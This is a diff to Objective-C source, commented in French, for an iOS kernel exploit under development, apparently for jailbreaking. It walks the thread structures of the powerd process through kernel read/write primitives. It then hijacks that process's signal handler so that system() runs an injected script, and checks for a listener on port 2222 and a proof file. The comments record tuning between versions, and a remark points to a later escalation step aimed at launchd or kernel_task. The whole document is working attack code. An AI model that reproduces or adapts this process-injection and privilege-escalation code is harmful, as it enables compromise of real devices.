@@ -1939,7 +1939,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v201 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v202 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -2015,7 +2015,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S38 (v201): on arme le fil qui n'est pas dans sigsuspend =====
+        // ===== S39 (v202): premier fil eligible, budget d'operations reduit =====
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2030,17 +2030,32 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         // C'est exactement ce que montrent v196 a v199 : siglist reste a
         // 0x40000000, le fil ne revient jamais de son appel systeme.
         //
-        // v201 enumere donc les uthread de la cible, lit le numero d'appel
+        // v202 enumere donc les uthread de la cible, lit le numero d'appel
         // systeme de CHACUN (lecture gratuite de notre propre memoire, le cache
         // partage est a la meme adresse), et arme le premier fil qui n'est pas
         // dans sigsuspend.  On arme un seul fil : l'ANE est le goulot, et
         // armer deux fils a fait echouer v200 (payload=0/12).
+        //
+        // v202 a mesure : le fil 1 de powerd est dans kevent64 (368), et il a
+        // ete arme (12/12 ecritures, armement complet).  Mais l'enumeration de
+        // quatre fils coutait 36 operations, et l'ANE s'epuisait avant la charge
+        // utile sur le run suivant (ecrits=0/12).
+        //
+        // v202 corrige :
+        //   - l'enumeration s'arrete au PREMIER fil eligible et ne lit que
+        //     4 champs par fil (etat, pointeur d'etat, pc, siglist) ; le neon et
+        //     le sp ne sont lus que pour le fil retenu ;
+        //   - krw_transport_quiesce() est appele AVANT la charge utile ;
+        //   - les reprises passent a 5 tentatives de 300 ms ;
+        //   - un armement incomplet declenche un NETTOYAGE immediat : un
+        //     ps_sigact/ps_trampact pose sans charge utile ferait appeler
+        //     system() avec une chaine invalide.
         {
             int (^wF2B)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
-                for (int i = 0; i < 3; i++) {
+                for (int i = 0; i < 5; i++) {
                     int st = krw_kwrite64_f2b(a, v);
                     if (st == KRWStatusOK) return st;
-                    usleep(150000);
+                    usleep(300000);
                 }
                 return KRWStatusPrimitiveFailed;
             };
@@ -2161,7 +2176,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 BOOL wOK = [script writeToFile:scriptPath atomically:YES
                                       encoding:NSUTF8StringEncoding error:&werr];
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S38_SCRIPT ecrit=%d chemin=%@ octets=%lu err=%@",
+                    @"S39_SCRIPT ecrit=%d chemin=%@ octets=%lu err=%@",
                     wOK ? 1 : 0, scriptPath, (unsigned long)script.length,
                     werr.localizedDescription ?: @"-"]];
             }
@@ -2173,7 +2188,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                                   credential:&dcred];
             b1bOps += 6;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S38_TARGET pid=%d ok=%d proc=%#llx inject=%d ops=%d",
+                @"S39_TARGET pid=%d ok=%d proc=%#llx inject=%d ops=%d",
                 targetPid, ok, dp, inject, b1bOps]];
 
             if (ok && dp && safe(dp)) {
@@ -2191,27 +2206,28 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 for (int n = 0; n < 4; n++) {
                     if (!safe(u) || u == 0) break;
                     uint64_t th = u - 0x5d0;
+                    // 4 champs seulement : etat, pointeur d'etat, pc, siglist.
+                    // Le neon et le sp ne sont lus que pour le fil retenu.
                     uint32_t st = 0, sl = 0;
-                    uint64_t rs = 0, rn = 0, sp = 0, pc = 0;
+                    uint64_t rs = 0, pc = 0;
                     rK(th + 0x1f0, &st, sizeof(st));
+                    b1bOps++;
+                    uint64_t sv = 0;
                     if (safe(th + 0x108)) {
                         rK(th + 0x108, &rs, sizeof(rs));
-                        rK(th + 0x118, &rn, sizeof(rn));
-                        b1bOps += 2;
+                        b1bOps++;
+                        sv = dec39(rs);
                     }
-                    uint64_t sv = dec39(rs), nn = dec39(rn);
+                    if (safe(sv + 0x108)) {
+                        rK(sv + 0x108, &pc, sizeof(pc));
+                        b1bOps++;
+                    }
                     uint64_t sg[2] = {0, 0};
                     if (safe(u + 0xf0)) {
                         rK(u + 0xf0, sg, sizeof(sg));
                         b1bOps++;
                         sl = (uint32_t)((sg[0] >> 32) & 0xffffffffULL);
                     }
-                    if (safe(sv + 0x100)) {
-                        rK(sv + 0x100, &sp, sizeof(sp));
-                        rK(sv + 0x108, &pc, sizeof(pc));
-                        b1bOps += 2;
-                    }
-                    sp &= 0x7fffffffffULL;
                     pc &= 0x7fffffffffULL;
                     // numero d'appel systeme : lecture de NOTRE memoire (gratuit)
                     int sysno = -999;
@@ -2231,23 +2247,22 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                                 sysno = -1;
                             }
                         } else {
-                            sysno = -2;   // pas dans un stub d'appel systeme
+                            sysno = -2;
                         }
                     }
                     nThreads++;
                     if (sysno == 410) nSigsuspend++;
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S38_THR n=%d uthread=%#llx thread=%#llx etat=%#x "
-                        @"siglist=%#x saved=%#llx neon=%#llx sp=%#llx pc=%#llx "
-                        @"syscall=%d w0=%08x w1=%08x ops=%d",
-                        n, u, th, st, sl, sv, nn, sp, pc, sysno, w0, w1,
-                        b1bOps]];
+                        @"S39_THR n=%d uthread=%#llx thread=%#llx etat=%#x "
+                        @"siglist=%#x saved=%#llx pc=%#llx syscall=%d "
+                        @"w0=%08x w1=%08x ops=%d",
+                        n, u, th, st, sl, sv, pc, sysno, w0, w1, b1bOps]];
                     // candidat : bloque, pas dans sigsuspend, rien en attente
-                    if (bU == 0 && sysno != 410 && sysno != -999 &&
-                        (st & 0xff) == 0x1 && sl == 0 && safe(nn) &&
-                        (nn & 0xf) == 0 && sp > 0x10000) {
-                        bU = u; bTh = th; bSaved = sv; bNeon = nn; bSp = sp;
-                        bState = st; bSig = sl; bSys = sysno;
+                    if (sysno != 410 && sysno != -999 && (st & 0xff) == 0x1 &&
+                        sl == 0 && safe(sv)) {
+                        bU = u; bTh = th; bSaved = sv; bState = st;
+                        bSig = sl; bSys = sysno;
+                        break;   // on s'arrete au premier eligible
                     }
                     uint64_t rawNext = 0;
                     if (!safe(u + 0x118)) break;
@@ -2260,8 +2275,27 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     if (nx == firstU || nx == u || !safe(nx)) break;
                     u = nx;
                 }
+                // le neon et le sp du fil retenu
+                if (bU != 0) {
+                    uint64_t rn = 0;
+                    if (safe(bTh + 0x118)) {
+                        rK(bTh + 0x118, &rn, sizeof(rn));
+                        b1bOps++;
+                        bNeon = dec39(rn);
+                    }
+                    if (safe(bSaved + 0x100)) {
+                        rK(bSaved + 0x100, &bSp, sizeof(bSp));
+                        b1bOps++;
+                    }
+                    bSp &= 0x7fffffffffULL;
+                    if (!(safe(bNeon) && (bNeon & 0xf) == 0 && bSp > 0x10000)) {
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S39_REJET neon=%#llx sp=%#llx", bNeon, bSp]];
+                        bU = 0;
+                    }
+                }
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S38_ENUM fils=%d sigsuspend=%d retenu=%d "
+                    @"S39_ENUM fils=%d sigsuspend=%d retenu=%d "
                     @"uthread=%#llx syscall=%d ops=%d",
                     nThreads, nSigsuspend, (bU != 0) ? 1 : 0, bU, bSys,
                     b1bOps]];
@@ -2293,9 +2327,14 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         targetSystem = systemAddr - mySlide + tgSlide;
                     }
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S38_SYMS system=%#llx cible=%#llx _exit=%#llx "
+                        @"S39_SYMS system=%#llx cible=%#llx _exit=%#llx "
                         @"slide=%#llx/%#llx", systemAddr, targetSystem,
                         exitAddr, mySlide, tgSlide]];
+
+                    // on rend la capacite ANE AVANT la charge utile
+                    int qst0 = krw_transport_quiesce(3000);
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S39_QUIESCE0 status=%d ops=%d", qst0, b1bOps]];
 
                     int wTramp0 = wF2B(trampAddr, targetSystem);
                     b1bOps++;
@@ -2317,11 +2356,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         b1bOps++;
                     }
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S38_PAYLOAD ecrits=%d/%d frameSP=%#llx charge=%#llx "
+                        @"S39_PAYLOAD ecrits=%d/%d frameSP=%#llx charge=%#llx "
                         @"ops=%d", nW, nq, frameSP, payloadAddr, b1bOps]];
                     int qst = krw_transport_quiesce(3000);
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S38_QUIESCE status=%d ops=%d", qst, b1bOps]];
+                        @"S39_QUIESCE status=%d ops=%d", qst, b1bOps]];
 
                     wF2B(bSaved + 0xf8, exitAddr);
                     int wAct = wF2B(actAddr, payloadAddr);
@@ -2345,11 +2384,31 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     int astOk = rK(bTh + 0x430, &astBase, sizeof(astBase));
                     b1bOps++;
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S38_ACT tramp=%d act=%d ast=%d astBase=%#llx ops=%d",
+                        @"S39_ACT tramp=%d act=%d ast=%d astBase=%#llx ops=%d",
                         wTramp0, wAct, astOk, astBase, b1bOps]];
+                    // armement incomplet : on nettoie tout de suite.  Un
+                    // ps_sigact/ps_trampact pose sans charge utile ferait
+                    // appeler system() avec une chaine invalide.
+                    if (nW < nq || wTramp0 != KRWStatusOK ||
+                        wAct != KRWStatusOK) {
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S39_ABORT armement incomplet "
+                            @"(payload=%d/%d tramp=%d act=%d) -> nettoyage",
+                            nW, nq, wTramp0, wAct]];
+                        wF2B(actAddr, 0);
+                        wF2B(trampAddr, 0);
+                        if (have550) {
+                            wF2B(dp + 0x550, w550);
+                        }
+                        if (haveSigw) {
+                            wF2B(bU + 0xf0, sigw2[0]);
+                        }
+                        b1bOps += 4;
+                        canInject = NO;
+                    }
                 } else if (inject) {
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S38_NO_THREAD aucun fil eligible "
+                        @"S39_NO_THREAD aucun fil eligible "
                         @"(fils=%d sigsuspend=%d)", nThreads, nSigsuspend]];
                 }
 
@@ -2369,7 +2428,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 uint32_t firstNotify = notify_post(wakeNames[0]);
                 wakePosts++;
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S38_WAKE premier notify_post=%u noms=%u", firstNotify,
+                    @"S39_WAKE premier notify_post=%u noms=%u", firstNotify,
                     wakeCount]];
                 dispatch_async(dispatch_get_global_queue(
                     QOS_CLASS_DEFAULT, 0), ^{
@@ -2425,12 +2484,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         livre = (sl & bit) ? 0 : 1;
                     }
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S38_WAIT t=%.0f s posts=%u siglist=%#x livre=%d "
+                        @"S39_WAIT t=%.0f s posts=%u siglist=%#x livre=%d "
                         @"ops=%d", elapsed, wakePosts, sl, livre, b1bOps]];
                     if (livre) { delivered = 1; break; }
                 }
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S38_WAKE_FIN posts=%u livre=%d", wakePosts, delivered]];
+                    @"S39_WAKE_FIN posts=%u livre=%d", wakePosts, delivered]];
                 usleep(6000000);
 
                 // ---------- 6) nettoyage : seulement si livre ----------
@@ -2445,10 +2504,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     }
                     b1bOps += 4;
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S38_CLEAN livre=1 ops=%d", b1bOps]];
+                        @"S39_CLEAN livre=1 ops=%d", b1bOps]];
                 } else if (inject) {
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S38_LAISSE_ARME livre=0 — le signal reste arme "
+                        @"S39_LAISSE_ARME livre=0 — le signal reste arme "
                         @"dans %d", targetPid]];
                 }
 
@@ -2465,7 +2524,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         ? connect(s, (struct sockaddr *)&sa, sizeof(sa)) : -1;
                     int e = errno;
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S38_PORT2222 rc=%d errno=%d", c, e]];
+                        @"S39_PORT2222 rc=%d errno=%d", c, e]];
                     if (s >= 0) close(s);
                 }
 
@@ -2477,18 +2536,18 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                                                           error:nil];
                 }
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S38_PROOF present=%d contenu=%@", content ? 1 : 0,
+                    @"S39_PROOF present=%d contenu=%@", content ? 1 : 0,
                     content ?: @"(absent)"]];
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S38_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
+                @"S39_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v201: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v202: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
